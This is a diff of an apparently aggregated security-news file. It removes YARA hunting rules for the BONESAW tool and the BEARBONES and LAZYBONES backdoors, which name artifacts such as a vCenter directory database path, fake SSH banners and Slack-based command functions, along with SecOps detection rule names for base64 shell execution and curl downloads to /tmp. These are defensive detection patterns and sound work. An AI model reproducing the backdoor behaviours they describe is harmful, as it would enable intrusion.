-rule G_Hunting_Utility_BONESAW_2 { meta: author = "Google Threat Intelligence Group" strings: $s_mdb_path = "/storage/db/vmware-vmdir/data.mdb" ascii $s_srp_prime_n = "AC6BDB41324A9A9BF166DE5E1389582FAF72B6651987EE07FC3192943DB56050" ascii $s_uuid_dbcp = "72c780fe-af6b-42ba-9b02-f61f4ccc98ed" ascii nocase $c_uuid_dbcp = { fe 80 c7 72 6b af ba 42 9b 02 f6 1f 4c cc 98 ed } $s_uuid_srp_verf = "c7e94609-6ab0-4767-8e92-b6485bff1649" ascii nocase $c_uuid_srp_verf = { 09 46 e9 c7 b0 6a 67 47 8e 92 b6 48 5b ff 16 49 } condition: uint32(0) == 0x464C457F and $s_mdb_path and $s_srp_prime_n and ($s_uuid_dbcp or $c_uuid_dbcp) and ($s_uuid_srp_verf or $c_uuid_srp_verf) }
-
-rule G_Hunting_Backdoor_BEARBONES_1 { meta: author = "Google Threat Intelligence Group" strings: $c_sha256_len = { BA 0E 00 00 00 4C 89 E7 48 89 EE } $s_banner = "SSH-2.0-pulsesecure_" ascii $s_rsa_key = "/tmp/rsa_host_key" ascii $s_ecdsa_key = "/tmp/ecdsa_host_key" ascii $s_dss_key = "/tmp/dss_host_key" ascii condition: uint32(0) == 0x464C457F and ($c_sha256_len or $s_banner) and 2 of ($s_*) }
-
-rule G_Hunting_Backdoor_LAZYBONES_1 { meta: author = "Google Threat Intelligence Group" strings: $fn1 = "main.AesCtfCrypt_fromconf" ascii wide $fn2 = "main.AesCtfDecrypt_fromconf" ascii wide $fn3 = "main.uploadSlackFile" ascii wide $fn4 = "main.getLastMessage" ascii wide $fn5 = "main.exec_my" ascii wide $api1 = "https://slack.com/api/files.getUploadURLExternal" ascii wide $api2 = "https://slack.com/api/files.completeUploadExternal" ascii wide $api3 = "https://slack.com/api/conversations.history" ascii wide $str1 = "ok,current sleep is:" ascii wide $str2 = "get but not function" ascii wide $str3 = "readfile fail:" ascii wide condition: uint32(0) == 0x464c457f and ( 3 of ($fn*) or (2 of ($api*) and 2 of ($str*)) ) }
-
-Google Security Operations (SecOps)
-
-Google SecOps customers have access to these broad category rules and more under the Mandiant Frontline Threats, Mandiant Intel Emerging Threats, and Mandiant Hunt Endpoint Identification Rules rule packs. The activity discussed in the blog post is detected in Google SecOps under the rule names:
-
-VMware vCenter VAMI API SSH Enablement
-
-Base64 Encoded Shell Command Execution
-
-Linux Web Server Process Echo Base64 Encoded String
-
-Suspicious Curl Network Connection to Staging Directory
-
-Suspicious Curl Download to tmp
-
-Acknowledgements
-
-This analysis would not have been possible without the assistance of Stuart Carrera and the FLARE team. We also appreciate Broadcom for their collaboration against this threat.
-
 ### [30 Years of Gatekeeper Asymmetry Doom: The Paradox that Makes Powerful LLMs More Vulnerable](https://research.checkpoint.com/2026/30-years-of-gatekeeper-asymmetry-doom-the-paradox-that-makes-powerful-llms-more-vulnerable/)
 2026-11-19 · Check Point Research · Check Point
 
@@ -45743,7 +45112,7 @@ Stay in touch
 Hi there! We are Nir Ohfeld and Tomer Schwartz from the Wiz Research Team (@wiz_io). We are a group of veteran white-hat hackers with a single goal: to make the cloud a safer place for everyone. We focus on finding new attack vectors in cloud software and uncovering isolation issues in the systems organizations depend on. We would love to hear from you on X or at research@wiz.io.
 
 ### [How Cloudflare WAF helps protect against Java4Shell (CVE-2026-114938)](https://blog.cloudflare.com/java4shell-waf-protection/)
-2026-11-18 · Cloudflare Security · Cloudflare
+2026-11-18 · Cloudflare Blog · Cloudflare
 
 > Calif reported developing its first working local exploit in about three hours with the help of AI agents, so we expect other attackers to build exploit chains quickly
 
